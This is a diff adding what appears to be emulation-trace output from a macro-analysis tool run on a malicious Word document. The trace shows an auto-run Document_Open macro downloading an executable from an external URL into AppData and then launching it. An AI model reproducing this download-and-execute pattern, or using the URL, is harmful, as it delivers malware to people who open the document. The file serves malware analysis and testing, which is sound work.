@@ -1,0 +1,12 @@
+VBA:word/vbaProject.bin/ThisDocument.cls:16::Document_Open , FullEvaluation    , Document_Open()
+VBA:word/vbaProject.bin/ThisDocument.cls:26::ChangeNumbers , FullEvaluation    , ChangeNumbers()
+VBA:word/vbaProject.bin/ThisDocument.cls:28::ChangeNumbers , FullEvaluation    , text1 = "filetest.EXE"
+VBA:word/vbaProject.bin/ThisDocument.cls:28::ChangeNumbers , StringValue       , text1 -> "filetest.EXE"
+VBA:word/vbaProject.bin/ThisDocument.cls:29::ChangeNumbers , EnvEmulation      , Environ("AppData") -> "C:\\Users\\Public\\AppData\\Roaming"
+VBA:word/vbaProject.bin/ThisDocument.cls:29::ChangeNumbers , FullEvaluation    , text2 = "C:\\Users\\Public\\AppData\\Roamingfiletest.EXE"
+VBA:word/vbaProject.bin/ThisDocument.cls:29::ChangeNumbers , StringValue       , text2 -> "C:\\Users\\Public\\AppData\\Roamingfiletest.EXE"
+VBA:word/vbaProject.bin/ThisDocument.cls:31::ChangeNumbers , FullEvaluation    , text = "http://www.ilaunchmanager.com/x/wp-content/plugins/fb-infiltrator-personal/dl.php"
+VBA:word/vbaProject.bin/ThisDocument.cls:31::ChangeNumbers , StringValue       , text -> "http://www.ilaunchmanager.com/x/wp-content/plugins/fb-infiltrator-personal/dl.php"
+VBA:word/vbaProject.bin/ThisDocument.cls:40::ChangeText , FullEvaluation    , ChangeText()
+VBA:word/vbaProject.bin/ThisDocument.cls:42::ChangeText , HostAction        , urlmon!URLDownloadToFileA(0, "http://www.ilaunchmanager.com/x/wp-content/plugins/fb-infiltrator-personal/dl.php", "C:\\Users\\Public\\AppData\\Roamingfiletest.EXE", 0, 0)
+VBA:word/vbaProject.bin/ThisDocument.cls:43::ChangeText , HostAction        , shell32.dll!ShellExecuteA(0, "open", "C:\\Users\\Public\\AppData\\Roamingfiletest.EXE", "", "", vbNormalFocus)
